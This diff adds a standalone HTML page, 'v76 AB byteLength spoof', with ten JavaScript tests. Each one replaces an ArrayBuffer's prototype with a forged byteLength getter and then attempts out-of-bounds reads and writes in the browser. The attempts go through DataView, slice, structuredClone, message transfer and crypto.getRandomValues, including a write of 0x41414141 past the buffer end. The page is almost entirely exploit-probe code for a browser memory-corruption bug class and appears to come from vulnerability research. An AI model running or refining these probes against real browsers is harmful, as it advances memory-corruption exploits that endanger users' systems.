@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html><head><title>v76 AB byteLength spoof</title>
+<style>body{background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap}</style>
+</head><body><script>
+var log = '';
+function p(s) { log += s + '\n'; document.body.textContent = log; }
+p('BUILD:v76');
+p('UA: ' + navigator.userAgent);
+
+// Test 1: DataView on spoofed-byteLength AB
+p('=== T1: DataView on spoofed AB ===');
+try {
+  var ab = new ArrayBuffer(100);
+  var u8 = new Uint8Array(ab);
+  for (var i = 0; i < 100; i++) u8[i] = i;
+  Object.setPrototypeOf(ab, { get byteLength() { return 1000; } });
+  p('ab.byteLength=' + ab.byteLength);
+  try {
+    var dv = new DataView(ab);
+    p('DV created! dv.byteLength=' + dv.byteLength);
+    p('dv[0]=' + dv.getUint8(0) + ' dv[99]=' + dv.getUint8(99));
+    try {
+      var oob = dv.getUint8(100);
+      p('*** OOB READ dv[100]=' + oob + ' ***');
+      var oob200 = dv.getUint8(200);
+      p('*** OOB READ dv[200]=' + oob200 + ' ***');
+    } catch(e) { p('dv[100] err: ' + e.message.substring(0,60)); }
+  } catch(e) { p('DV create err: ' + e.message.substring(0,60)); }
+} catch(e) { p('t1 err: ' + e.message); }
+
+// Test 2: DataView with explicit length on spoofed AB
+p('=== T2: DV explicit len ===');
+try {
+  var ab2 = new ArrayBuffer(100);
+  Object.setPrototypeOf(ab2, { get byteLength() { return 1000; } });
+  try {
+    var dv2 = new DataView(ab2, 0, 500);
+    p('DV(ab,0,500): byteLength=' + dv2.byteLength);
+    try {
+      p('dv2[0]=' + dv2.getUint8(0) + ' dv2[200]=' + dv2.getUint8(200));
+      p('*** OOB READ CONFIRMED ***');
+    } catch(e) { p('dv2 read err: ' + e.message.substring(0,60)); }
+  } catch(e) { p('DV(500) err: ' + e.message.substring(0,60)); }
+} catch(e) { p('t2 err: ' + e.message); }
+
+// Test 3: DataView write OOB on spoofed AB
+p('=== T3: DV write OOB ===');
+try {
+  var ab3 = new ArrayBuffer(100);
+  var orig = new Uint8Array(ab3);
+  for (var i = 0; i < 100; i++) orig[i] = 0xAA;
+  Object.setPrototypeOf(ab3, { get byteLength() { return 1000; } });
+  try {
+    var dv3 = new DataView(ab3);
+    try {
+      dv3.setUint8(100, 0x42);
+      p('*** OOB WRITE at 100! ***');
+      dv3.setUint32(104, 0x41414141, true);
+      p('*** OOB WRITE 4 bytes at 104! ***');
+    } catch(e) { p('dv3 write err: ' + e.message.substring(0,60)); }
+  } catch(e) { p('DV3 err: ' + e.message.substring(0,60)); }
+} catch(e) { p('t3 err: ' + e.message); }
+
+// Test 4: Spoof before DV creation vs after
+p('=== T4: spoof timing ===');
+try {
+  var ab4 = new ArrayBuffer(100);
+  var dv4 = new DataView(ab4);
+  p('pre-spoof: dv4.byteLength=' + dv4.byteLength);
+  Object.setPrototypeOf(ab4, { get byteLength() { return 2000; } });
+  p('post-spoof: ab4.byteLength=' + ab4.byteLength);
+  p('post-spoof: dv4.byteLength=' + dv4.byteLength);
+  try {
+    var oob = dv4.getUint8(150);
+    p('*** OOB via pre-existing DV: ' + oob + ' ***');
+  } catch(e) { p('dv4[150] err: ' + e.message.substring(0,60)); }
+} catch(e) { p('t4 err: ' + e.message); }
+
+// Test 5: slice on spoofed AB
+p('=== T5: AB.slice spoofed ===');
+try {
+  var ab5 = new ArrayBuffer(100);
+  var u5 = new Uint8Array(ab5);
+  for (var i = 0; i < 100; i++) u5[i] = i;
+  Object.setPrototypeOf(ab5, { get byteLength() { return 500; } });
+  try {
+    var sliced = ab5.slice(0, 200);
+    p('slice(0,200): byteLength=' + sliced.byteLength);
+    if (sliced.byteLength > 100) {
+      var sv = new Uint8Array(sliced);
+      p('*** OOB slice! [100]=' + sv[100] + ' [199]=' + sv[199] + ' ***');
+    }
+  } catch(e) { p('slice err: ' + e.message.substring(0,60)); }
+} catch(e) { p('t5 err: ' + e.message); }
+
+// Test 6: structuredClone spoofed AB
+p('=== T6: SC spoofed AB ===');
+try {
+  var ab6 = new ArrayBuffer(100);
+  var u6 = new Uint8Array(ab6);
+  for (var i = 0; i < 100; i++) u6[i] = i;
+  Object.setPrototypeOf(ab6, { get byteLength() { return 500; } });
+  try {
+    var cloned = structuredClone(ab6);
+    p('SC: cloned.byteLength=' + cloned.byteLength);
+    if (cloned.byteLength > 100) {
+      var cv = new Uint8Array(cloned);
+      p('*** OOB clone! [100]=' + cv[100] + ' ***');
+    }
+  } catch(e) { p('SC err: ' + e.message.substring(0,60)); }
+} catch(e) { p('t6 err: ' + e.message); }
+
+// Test 7: postMessage transfer spoofed AB
+p('=== T7: MC transfer spoofed ===');
+try {
+  var ab7 = new ArrayBuffer(100);
+  Object.setPrototypeOf(ab7, { get byteLength() { return 500; } });
+  var ch = new MessageChannel();
+  try {
+    ch.port1.postMessage(null, [ab7]);
+    p('transfer OK, ab7.byteLength=' + ab7.byteLength);
+  } catch(e) { p('transfer err: ' + e.message.substring(0,60)); }
+  ch.port1.close();
+  ch.port2.close();
+} catch(e) { p('t7 err: ' + e.message); }
+
+// Test 8: crypto.getRandomValues on TA from spoofed AB
+p('=== T8: gRV on spoofed ===');
+try {
+  var ab8 = new ArrayBuffer(100);
+  Object.setPrototypeOf(ab8, { get byteLength() { return 1000; } });
+  p('ab8.byteLength=' + ab8.byteLength);
+  var ta8 = new Uint8Array(ab8);
+  p('ta8.length=' + ta8.length + ' ta8.byteLength=' + ta8.byteLength);
+  try {
+    crypto.getRandomValues(ta8);
+    p('gRV OK on ta8');
+  } catch(e) { p('gRV err: ' + e.message.substring(0,60)); }
+} catch(e) { p('t8 err: ' + e.message); }
+
+// Test 9: Multiple getters on AB prototype
+p('=== T9: full AB proto ===');
+try {
+  var ab9 = new ArrayBuffer(100);
+  var fakeProto = Object.create(ArrayBuffer.prototype);
+  Object.defineProperty(fakeProto, 'byteLength', { get: function() { return 2000; } });
+  Object.setPrototypeOf(ab9, fakeProto);
+  p('ab9.byteLength=' + ab9.byteLength);
+  p('ab9 instanceof AB=' + (ab9 instanceof ArrayBuffer));
+  try {
+    var dv9 = new DataView(ab9);
+    p('DV9: byteLength=' + dv9.byteLength);
+    try {
+      p('dv9[150]=' + dv9.getUint8(150));
+      p('*** OOB WITH REAL PROTO CHAIN ***');
+    } catch(e) { p('dv9[150] err: ' + e.message.substring(0,60)); }
+  } catch(e) { p('DV9 err: ' + e.message.substring(0,60)); }
+} catch(e) { p('t9 err: ' + e.message); }
+
+// Test 10: Resizable AB + proto spoof
+p('=== T10: RAB + spoof ===');
+try {
+  var rab = new ArrayBuffer(100, { maxByteLength: 200 });
+  if (!rab.resizable) { p('RAB not resizable'); }
+  else {
+    Object.setPrototypeOf(rab, { get byteLength() { return 500; } });
+    p('rab.byteLength=' + rab.byteLength);
+    try {
+      var dv10 = new DataView(rab);
+      p('DV10: byteLength=' + dv10.byteLength);
+    } catch(e) { p('DV10 err: ' + e.message.substring(0,60)); }
+  }
+} catch(e) { p('t10 err: ' + e.message); }
+
+p('=== DONE ===');
+</script></body></html>
